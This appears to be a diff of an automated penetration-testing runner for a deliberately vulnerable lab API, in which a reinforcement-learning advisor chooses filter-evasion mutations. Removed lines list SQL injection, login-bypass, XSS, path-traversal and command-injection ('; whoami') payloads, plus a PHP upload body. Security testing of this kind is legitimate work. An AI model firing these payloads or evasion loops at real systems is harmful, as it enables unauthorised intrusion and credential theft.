@@ -39,8 +39,15 @@ try:
     from agent.poc_generator import PoCGenerator
     from agent.recon import APIReconAgent
     from agent.store import RunStore, case_key, result_key
-    from agent.synthesizer import OpenAPIPayloadSynthesizer
-    from agent.tools import AuthSession, DispatchResult, HttpDispatcher, SqlmapApiWrapper, confirm_exploitation
+    from agent.synthesizer import FALLBACK_TEST_CASES, OpenAPIPayloadSynthesizer
+    from agent.tools import (
+        AuthSession,
+        DispatchResult,
+        HttpDispatcher,
+        SqlmapApiWrapper,
+        build_request_parts,
+        confirm_exploitation,
+    )
     from environment.actions import ACTIONS
     from environment.pentest_env import encode_pentest_state_64d, get_valid_actions_for_case
 except ImportError:
@@ -48,13 +55,26 @@ except ImportError:
     from .agent.crawler import Crawler  # type: ignore
     from .agent.evasion import EvasionEngine, suggest_chain  # type: ignore
     from .agent.exploits import LogicExploitEngine  # type: ignore
-    from .agent.oob import DELAY_PAYLOADS, BlindVerifier, DNSCallbackServer, OOBCallbackServer, build_dns_oob_payload  # type: ignore
+    from .agent.oob import (  # type: ignore
+        DELAY_PAYLOADS,
+        BlindVerifier,
+        DNSCallbackServer,
+        OOBCallbackServer,
+        build_dns_oob_payload,
+    )
     from .agent.pentest_advisor import PentestDQNAdvisor  # type: ignore
     from .agent.poc_generator import PoCGenerator  # type: ignore
     from .agent.recon import APIReconAgent  # type: ignore
     from .agent.store import RunStore, case_key, result_key  # type: ignore
-    from .agent.synthesizer import OpenAPIPayloadSynthesizer  # type: ignore
-    from .agent.tools import AuthSession, DispatchResult, HttpDispatcher, SqlmapApiWrapper, confirm_exploitation  # type: ignore
+    from .agent.synthesizer import FALLBACK_TEST_CASES, OpenAPIPayloadSynthesizer  # type: ignore
+    from .agent.tools import (  # type: ignore
+        AuthSession,
+        DispatchResult,
+        HttpDispatcher,
+        SqlmapApiWrapper,
+        build_request_parts,
+        confirm_exploitation,
+    )
     from .environment.actions import ACTIONS  # type: ignore
     from .environment.pentest_env import (  # type: ignore
         encode_pentest_state_64d,
@@ -67,63 +87,7 @@ logger = logging.getLogger("attack_lab.runner")
 # 1. Target Vulnerability Test Cases & Attack Surface Mapping
 # =============================================================================
 
-DEFAULT_TEST_CASES: list[dict[str, Any]] = [
-    {
-        "endpoint": "/api/v1/vulnerable/books/search/",
-        "method": "GET",
-        "family": "SQL_INJECTION",
-        "campaign": "sqli",
-        "param_name": "q",
-        "request_type": "query",
-        "baseline_payload": "python' UNION SELECT id, username, email, password FROM auth_user --",
-        "extra_fields": {},
-        "bypass_keywords": ["title", "author", "id", "book", "results"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/auth/login/",
-        "method": "POST",
-        "family": "SQL_INJECTION",
-        "campaign": "sqli",
-        "param_name": "username",
-        "request_type": "json",
-        "baseline_payload": "admin' OR '1'='1",
-        "extra_fields": {"password": "password123"},
-        "bypass_keywords": ["token", "access_token", "login successful", "welcome"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/reviews/",
-        "method": "POST",
-        "family": "XSS",
-        "campaign": "xss",
-        "param_name": "comment",
-        "request_type": "json",
-        "baseline_payload": "<script>alert('PBL6_XSS')</script>",
-        "extra_fields": {"book_id": 1, "author": "Attacker"},
-        "bypass_keywords": ["review", "id", "created", "comment"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/files/download/",
-        "method": "GET",
-        "family": "PATH_TRAVERSAL",
-        "campaign": "traversal",
-        "param_name": "file",
-        "request_type": "query",
-        "baseline_payload": "../../bookstore/settings/base.py",
-        "extra_fields": {},
-        "bypass_keywords": ["SECRET_KEY", "root:", "settings", "DEBUG"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/admin/ping/",
-        "method": "POST",
-        "family": "COMMAND_INJECTION",
-        "campaign": "cmd",
-        "param_name": "host",
-        "request_type": "json",
-        "baseline_payload": "127.0.0.1; whoami",
-        "extra_fields": {},
-        "bypass_keywords": ["root", "bytes from", "PING", "ttl"],
-    },
-]
+DEFAULT_TEST_CASES: list[dict[str, Any]] = list(FALLBACK_TEST_CASES[:5])
 
 CAMPAIGN_MAP: dict[str, set[str]] = {
     "sqli": {"sqli", "sql_injection", "auth_bypass"},
@@ -447,82 +411,8 @@ def _request_parts_for_payload(
     case: dict[str, Any],
     payload: str,
 ) -> tuple[str, dict[str, Any] | None, dict[str, Any] | None, dict[str, Any] | None, dict[str, Any] | None, str | None, dict[str, str] | None]:
-    """Build (target_path, params, json_data, form_data, files, content, headers) cho một payload.
-
-    Dùng chung cho vòng đột biến chính, kiểm chứng blind và probe OOB để mọi
-    đường gửi payload đi qua cùng một cách đóng gói theo request_type.
-    request_type "multipart" (file upload): files={param: (tên file,
-    nội dung file, content-type)}, form_data mang các field còn lại.
-    request_type "multipart-form": multipart tổng quát (không phải
-    upload file) — payload là giá trị 1 field thường, files={param:
-    (None, payload)} ép httpx dùng multipart/form-data (files={} rỗng
-    thì httpx vẫn gửi application/x-www-form-urlencoded).
-    request_type "xml": content là toàn bộ body XML thô + header
-    Content-Type: application/xml (payload không đóng gói JSON).
-    request_type "graphql": json_data={"query": payload} (+ "variables"
-    từ extra_fields nếu có) — payload là toàn bộ câu query GraphQL.
-    """
-    endpoint = case["endpoint"]
-    param_name = case["param_name"]
-    request_type = case.get("request_type", "query")
-    extra_fields = case.get("extra_fields", {})
-    params: dict[str, Any] | None = None
-    json_data: dict[str, Any] | None = None
-    form_data: dict[str, Any] | None = None
-    files: dict[str, Any] | None = None
-    content: str | None = None
-    headers: dict[str, str] | None = None
-    target_path = endpoint
-
-    if request_type == "multipart":
-        content_multipart = case.get("upload_content") or '<?php echo "PBL6_UPLOAD"; ?>'
-        content_type = case.get("upload_content_type") or "application/octet-stream"
-        files = {param_name: (str(payload), content_multipart, content_type)} if param_name else None
-        form_data = dict(extra_fields) if extra_fields else None
-    elif request_type == "xml":
-        content = str(payload)
-        headers = {"Content-Type": "application/xml"}
-    elif request_type == "graphql":
-        json_data = {"query": str(payload)}
-        if extra_fields:
-            json_data["variables"] = dict(extra_fields)
-    elif request_type == "multipart-form":
-        form_data = dict(extra_fields) if extra_fields else None
-        if param_name:
-            files = {param_name: (None, str(payload))}
-    elif request_type == "query":
-        params = {}
-        if param_name:
-            params[param_name] = payload
-        if extra_fields:
-            params.update(extra_fields)
-        if not params:
-            params = None
-    elif request_type == "form":  # [Thêm mới] Xử lý form-urlencoded
-        form_data = {}
-        if param_name:
-            form_data[param_name] = payload
-        if extra_fields:
-            form_data.update(extra_fields)
-        if not form_data:
-            form_data = None
-    elif request_type == "path":
-        placeholder = f"{{{param_name}}}"
-        if placeholder in target_path:
-            target_path = target_path.replace(placeholder, str(payload))
-        elif "{" in target_path and "}" in target_path:
-            import re
-            target_path = re.sub(r"\{[^}]+\}", str(payload), target_path)
-        if extra_fields:
-            json_data = dict(extra_fields)
-    else:
-        json_data = {}
-        if param_name:
-            json_data[param_name] = payload
-        if extra_fields:
-            json_data.update(extra_fields)
-        if not json_data:
-            json_data = None
+    """Delegates HTTP payload packing to shared agent.tools.build_request_parts (A-28)."""
+    _, target_path, params, json_data, form_data, files, content, headers = build_request_parts(case, payload)
     return target_path, params, json_data, form_data, files, content, headers
 
 
@@ -584,10 +474,16 @@ def _save_poc_files(
         return []
 
 
-def _locked_recommend(advisor: Any, lock: threading.Lock, state: Any, specs: Any) -> tuple[Any, Any]:
-    """advisor.recommend dưới lock (chạy song song: tránh race trên _session_bias)."""
+def _locked_recommend(
+    advisor: Any,
+    lock: threading.Lock,
+    state: Any,
+    specs: Any,
+    session_bias: dict[str, float] | None = None,
+) -> tuple[Any, Any]:
+    """advisor.recommend dưới lock (chạy song song: tránh race trên advisor/session_bias)."""
     with lock:
-        return advisor.recommend(state, specs, top_k=5)
+        return advisor.recommend(state, specs, top_k=5, session_bias=session_bias)
 
 
 def execute_endpoint_test(
@@ -604,6 +500,7 @@ def execute_endpoint_test(
     oob_timeout: float = 5.0,
     advisor_lock: threading.Lock | None = None,
     dns_server: DNSCallbackServer | None = None,
+    session_bias: dict[str, float] | None = None,
 ) -> dict[str, Any]:
     endpoint = case["endpoint"]
     method = case["method"].upper()
@@ -616,6 +513,8 @@ def execute_endpoint_test(
 
     rounds_telemetry: list[dict[str, Any]] = []
     used_techniques: list[str] = []
+    tried_action_ids: set[str] = set()
+    current_action: str | None = None
     current_payload = baseline_payload
     current_technique = "baseline_probe"
     bypassed = False
@@ -688,6 +587,19 @@ def execute_endpoint_test(
         rounds_telemetry.append(round_info)
         used_techniques.append(current_technique)
 
+        if mode == "ai_agent" and attempt > 1 and current_action and isinstance(advisor, PentestDQNAdvisor):
+            reward = 0.0
+            if 200 <= dispatch_res.status_code < 300 and not dispatch_res.is_blocked:
+                reward = 0.5
+            elif dispatch_res.is_blocked or dispatch_res.status_code in (403, 429):
+                reward = -0.25
+            if reward != 0.0:
+                if advisor_lock is not None:
+                    with advisor_lock:
+                        advisor.record_feedback(current_action, reward, session_bias=session_bias)
+                else:
+                    advisor.record_feedback(current_action, reward, session_bias=session_bias)
+
         if dispatch_res.confirmed_bypass or (200 <= dispatch_res.status_code < 300 and not dispatch_res.is_blocked):
             bypassed = True
             poc_files = _save_poc_files(
@@ -713,8 +625,15 @@ def execute_endpoint_test(
 
         if dispatch_res.is_blocked and attempt < effective_rounds:
             selected_tech: str | None = None
+            chain = (
+                suggest_chain(family, chain_length)
+                if chain_mode == "auto" and not chain_attempted
+                else []
+            )
+            unused_singles = [t for t in engine.get_available_techniques(family) if t not in used_techniques]
+            should_chain = bool(chain and (consecutive_blocks >= 2 or not unused_singles))
 
-            if mode == "ai_agent" and advisor and advisor.available:
+            if mode == "ai_agent" and advisor and advisor.available and not should_chain:
                 try:
                     available_techniques = engine.get_available_techniques(family)
                     unused_techs = [t for t in available_techniques if t not in used_techniques]
@@ -724,8 +643,8 @@ def execute_endpoint_test(
                             for s in get_valid_actions_for_case(
                                 family=family,
                                 phase="evasion",
-                                tried_action_ids=set(),
-                                consecutive_blocks=attempt,
+                                tried_action_ids=tried_action_ids,
+                                consecutive_blocks=consecutive_blocks,
                                 can_pivot=False,
                             )
                             if s.transformation in unused_techs
@@ -741,33 +660,27 @@ def execute_endpoint_test(
                                 last_status=dispatch_res.status_code,
                                 rule_score=0.0,
                                 threat_score=0.0,
-                                consecutive_blocks=attempt,
+                                consecutive_blocks=consecutive_blocks,
                                 available_actions=valid_specs,
                             )
                             best_spec, _ = (
-                                advisor.recommend(state_64, valid_specs, top_k=5)
+                                advisor.recommend(state_64, valid_specs, top_k=5, session_bias=session_bias)
                                 if advisor_lock is None
-                                else _locked_recommend(advisor, advisor_lock, state_64, valid_specs)
+                                else _locked_recommend(advisor, advisor_lock, state_64, valid_specs, session_bias=session_bias)
                             )
                             if best_spec.transformation in available_techniques:
                                 selected_tech = best_spec.transformation
+                                current_action = best_spec.action_id
+                                tried_action_ids.add(best_spec.action_id)
                 except Exception:
                     selected_tech = None
-
-            # Chaining: khi đã chặn liên tiếp >= 2 lần (hoặc hết kỹ thuật đơn
-            # chưa dùng) thì thử ghép chuỗi thay vì đột biến đơn lẻ tiếp.
-            chain = (
-                suggest_chain(family, chain_length)
-                if chain_mode == "auto" and not chain_attempted
-                else []
-            )
-            unused_singles = [t for t in engine.get_available_techniques(family) if t not in used_techniques]
-            if chain and (consecutive_blocks >= 2 or not unused_singles):
+            if should_chain:
                 current_payload, current_technique = engine.mutate_chained(
                     payload=baseline_payload,
                     family=family,
                     techniques=chain,
                 )
+                current_action = None
                 chain_attempted = True
             else:
                 current_payload, current_technique = engine.mutate(
@@ -1112,7 +1025,7 @@ def run_campaign(
     resume: str | None = None,
     oob_dns_domain: str | None = None,
     oob_dns_port: int = 53,
-    oob_dns_host: str = "0.0.0.0",
+    oob_dns_host: str = "127.0.0.1",
     **kwargs: Any,
 ) -> dict[str, Any]:
     target = kwargs.get("target_url", target)
@@ -1134,8 +1047,7 @@ def run_campaign(
             output_path = candidate_out
 
     _surface_path = Path(surface) if surface else (_RUNNER_DIR / "scenarios" / "attack_surface.json")
-    default_v2 = _RUNNER_DIR / "models" / "pentest_dqn_v2.pt"
-    model_path = Path(model) if model else (default_v2 if default_v2.is_file() else (_RUNNER_DIR / "models" / "evasion_agent.pt"))
+    model_path = Path(model) if model else (_RUNNER_DIR / "models" / "pentest_dqn_v2.pt")
 
     logger.info("Initializing campaign runner [mode=%s, campaign=%s, dry_run=%s]", mode, campaign, dry_run)
 
@@ -1199,24 +1111,19 @@ def run_campaign(
             dns_server = None
 
     engine = EvasionEngine(dispatcher=dispatcher, max_attempts=max_rounds)
-    advisor: Any = None
+    advisor: PentestDQNAdvisor | None = None
     if mode == "ai_agent":
-        if model is None or "pentest_dqn_v2" in str(model_path):
-            v2_adv = PentestDQNAdvisor(model_dir=model_path)
-            advisor = v2_adv if v2_adv.available else DQNEvasionAdvisor(model_path=_RUNNER_DIR / "models" / "evasion_agent.pt")
-        else:
-            advisor = DQNEvasionAdvisor(model_path=model_path)
+        advisor = PentestDQNAdvisor(model_dir=model_path if model else None)
 
-    # Resume: chạy lại CHỈ các case chưa có kết quả của run cũ (campaign bị
-    # ngắt giữa chừng); bỏ qua bước tổng hợp case + crawl, dùng đúng case
-    # đã lưu. Kết quả cũ được gộp vào report cuối theo thứ tự case gốc.
     resumed_from: str | None = None
     resumed_results: list[dict[str, Any]] = []
     resume_full_cases: list[dict[str, Any]] | None = None
     if resume:
-        _store = RunStore(output_path.parent / "runs.db")
-        _old = _store.load_run(resume)
-        _store.close()
+        _resume_store = RunStore(output_path.parent / "runs.db")
+        try:
+            _old = _resume_store.load_run(resume)
+        finally:
+            _resume_store.close()
         if _old is None:
             raise ValueError(f"Không tìm thấy run {resume!r} trong store {output_path.parent / 'runs.db'}")
         completed_keys = {result_key(r) for r in _old["results"]}
@@ -1327,9 +1234,9 @@ def run_campaign(
         _store = None
         _run_id = None
 
-    # Lock cho DQN advisor khi chạy song song: recommend đọc _session_bias
-    # và chạy forward — khóa để 2 thread không đọc/ghi lệch nhau.
-    advisor_lock = threading.Lock() if concurrency > 1 and advisor is not None else None
+    advisor_lock = threading.Lock() if advisor is not None else None
+    store_lock = threading.Lock()
+    campaign_bias: dict[str, float] = {}
 
     def _run_one(case: dict[str, Any]) -> dict[str, Any]:
         res = execute_endpoint_test(
@@ -1346,18 +1253,18 @@ def run_campaign(
             oob_timeout=oob_timeout,
             advisor_lock=advisor_lock,
             dns_server=dns_server,
+            session_bias=campaign_bias,
         )
-        # Ghi tăng dần: case xong là có ngay trong runs.db (kể cả khi
-        # campaign bị ngắt sau đó). Index theo _saved_cases để resume gộp
-        # đúng thứ tự case gốc.
+        # Ghi tăng dần dưới lock: bảo vệ _store + _saved_count khi concurrency > 1 (A-29).
         if _store is not None and _run_id is not None:
             idx = _saved_case_index.get(case_key(case))
             if idx is not None:
-                try:
-                    _store.save_result(_run_id, idx, res)
-                    _saved_count[0] += 1
-                except Exception as exc:
-                    logger.debug("Không lưu được kết quả case vào store: %s", exc)
+                with store_lock:
+                    try:
+                        _store.save_result(_run_id, idx, res)
+                        _saved_count[0] += 1
+                    except Exception as exc:
+                        logger.debug("Không lưu được kết quả case vào store: %s", exc)
         return res
 
     # Cờ hoàn thành: chỉ True khi khối try chạy hết (không Ctrl-C/crash).
@@ -1544,17 +1451,21 @@ def run_campaign(
     run_id: str | None = None
     try:
         if _store is not None and _run_id is not None:
-            _store.update_run(_run_id, report)
-            run_id = _run_id
-            _store.close()
-            report["run_id"] = run_id
-            logger.info("Updated campaign run %s in store %s", run_id, output_path.parent / "runs.db")
+            try:
+                _store.update_run(_run_id, report)
+                run_id = _run_id
+                report["run_id"] = run_id
+                logger.info("Updated campaign run %s in store %s", run_id, output_path.parent / "runs.db")
+            finally:
+                _store.close()
         else:
-            _store = RunStore(output_path.parent / "runs.db")
-            run_id = _store.save_run(report, _saved_cases, resumed_from=resumed_from)
-            _store.close()
-            report["run_id"] = run_id
-            logger.info("Saved campaign run %s to store %s", run_id, output_path.parent / "runs.db")
+            fallback_store = RunStore(output_path.parent / "runs.db")
+            try:
+                run_id = fallback_store.save_run(report, _saved_cases, resumed_from=resumed_from)
+                report["run_id"] = run_id
+                logger.info("Saved campaign run %s to store %s", run_id, output_path.parent / "runs.db")
+            finally:
+                fallback_store.close()
     except Exception as exc:
         logger.warning("Không lưu được run vào store: %s", exc)
 
@@ -1704,13 +1615,13 @@ def build_arg_parser() -> argparse.ArgumentParser:
     )
     parser.add_argument(
         "-s", "--surface",
-        default=str(_RUNNER_DIR / "scenarios" / "attack_surface.json"),
-        help="Đường dẫn file đặc tả trinh sát bề mặt tấn công.",
+        default=None,
+        help="Đường dẫn file đặc tả trinh sát bề mặt tấn công (mặc định None để chạy live APIReconAgent).",
     )
     parser.add_argument(
         "--model",
-        default=str(_RUNNER_DIR / "models" / "evasion_agent.pt"),
-        help="Đường dẫn checkpoint PyTorch mô hình DQN.",
+        default=None,
+        help="Đường dẫn checkpoint/thư mục mô hình Pentest DQN v2 (mặc định None -> pentest_dqn_v2.pt).",
     )
     parser.add_argument(
         "-q", "--quiet",
@@ -1784,8 +1695,8 @@ def build_arg_parser() -> argparse.ArgumentParser:
     )
     parser.add_argument(
         "--oob-dns-host",
-        default="0.0.0.0",
-        help="Địa chỉ bind của DNS OOB listener.",
+        default="127.0.0.1",
+        help="Địa chỉ bind của DNS OOB listener (mặc định 127.0.0.1).",
     )
     parser.add_argument(
         "--logic",
